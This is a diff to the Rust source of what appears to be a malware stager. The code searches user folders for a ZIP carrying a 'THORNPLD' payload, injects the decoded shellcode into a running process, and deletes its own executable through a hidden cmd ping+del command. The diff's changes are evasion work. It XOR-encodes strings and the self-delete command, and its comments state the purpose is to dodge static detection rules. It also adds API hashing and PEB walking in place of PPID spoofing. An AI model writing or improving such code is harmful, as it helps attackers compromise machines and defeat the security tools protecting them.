@@ -1,7 +1,8 @@
+mod api_hash;
 mod config;
 mod dynload;
 mod injection;
-mod ppid_spoof;
+mod peb_walk;
 mod syscall;
 mod target_select;
 mod utils;
@@ -35,24 +36,42 @@ fn decode_blob(encrypted: &[u8]) -> Vec<u8> {
     blob
 }
 
+// XOR key for runtime string decoding. Different from dynload's 0x5A on
+// purpose — keeping literals out of .rdata is cheap insurance, but using the
+// same byte everywhere creates a recognisable pattern for static rules.
+const STR_KEY: u8 = 0x37;
+
+#[inline(never)]
+fn xor_decode(enc: &[u8]) -> String {
+    let bytes: Vec<u8> = enc.iter().map(|b| b ^ STR_KEY).collect();
+    String::from_utf8(bytes).unwrap_or_default()
+}
+
 fn self_delete() {
+    // "ping -n 3 127.0.0.1 >nul && del /f /q \"{}\"" XORed with STR_KEY.
+    // Kept out of .rdata to avoid static rules that key on the classic
+    // ping+del self-delete pattern.
+    const CMD_TEMPLATE: &[u8] = &[
+        0x47, 0x5e, 0x59, 0x50, 0x17, 0x1a, 0x59, 0x17, 0x04, 0x17, 0x06,
+        0x05, 0x00, 0x19, 0x07, 0x19, 0x07, 0x19, 0x06, 0x17, 0x09, 0x18,
+        0x53, 0x52, 0x41, 0x18, 0x59, 0x42, 0x5b, 0x5b, 0x17, 0x11, 0x11,
+        0x17, 0x53, 0x52, 0x5b, 0x17, 0x18, 0x51, 0x17, 0x18, 0x46, 0x17,
+        0x15, 0x4c, 0x4a, 0x15,
+    ];
+    const CMD_EXE: &[u8] = &[0x54, 0x5a, 0x53];  // "cmd"
+    const SLASH_C: &[u8] = &[0x18, 0x54];        // "/c"
+
     if let Ok(path) = std::env::current_exe() {
-        let cmd = format!("ping -n 3 127.0.0.1 >nul && del /f /q \"{}\"", path.display());
-        let _ = std::process::Command::new("cmd")
-            .args(["/c", &cmd])
+        let template = xor_decode(CMD_TEMPLATE);
+        let cmd      = template.replace("{}", &path.display().to_string());
+        let _ = std::process::Command::new(xor_decode(CMD_EXE))
+            .args([xor_decode(SLASH_C), cmd])
             .creation_flags(CREATE_NO_WINDOW)
             .spawn();
     }
 }
 
 fn main() {
-    // Resolve the PPID spoof parent (e.g. explorer.exe).
-    let ppid_name  = unsafe { config::STAGER_CONFIG.ppid_proc() }.to_owned();
-    let parent_pid = match ppid_spoof::find_pid(&ppid_name) {
-        Some(pid) => pid,
-        None      => return,
-    };
-
     // Search common user directories for a ZIP containing the THORNPLD blob.
     let mut search_dirs: Vec<std::path::PathBuf> = Vec::new();
     if let Ok(profile) = std::env::var("USERPROFILE") {
@@ -76,11 +95,22 @@ fn main() {
         .filter(|p| p.extension().and_then(|x| x.to_str()) == Some("zip"))
         .collect();
 
-    const MAGIC: &[u8] = b"THORNPLD";
+    // "THORNPLD" XOR-encoded with STR_KEY so the literal magic does not appear
+    // in .rdata. Decoded to a stack buffer at runtime.
+    const MAGIC_ENC: [u8; 8] = [0x63, 0x7f, 0x78, 0x65, 0x79, 0x67, 0x7b, 0x73];
+    let magic: [u8; 8] = {
+        let mut m = [0u8; 8];
+        let mut i = 0;
+        while i < 8 {
+            m[i] = MAGIC_ENC[i] ^ STR_KEY;
+            i += 1;
+        }
+        m
+    };
     let (zip_bytes, pos) = match zip_candidates.iter()
         .filter_map(|p| std::fs::read(p).ok())
         .find_map(|bytes| {
-            bytes.windows(8).position(|w| w == MAGIC).map(|pos| (bytes, pos))
+            bytes.windows(8).position(|w| w == magic).map(|pos| (bytes, pos))
         })
     {
         Some(pair) => pair,
@@ -98,8 +128,8 @@ fn main() {
         Err(_) => return,
     };
 
-    // target_select picks the best running process or falls back to spawning.
-    if injection::inject(parent_pid, &shellcode).is_err() {
+    // target_select picks the best running process; no process spawning, no PPID spoofing.
+    if injection::inject(&shellcode).is_err() {
         return;
     }
 
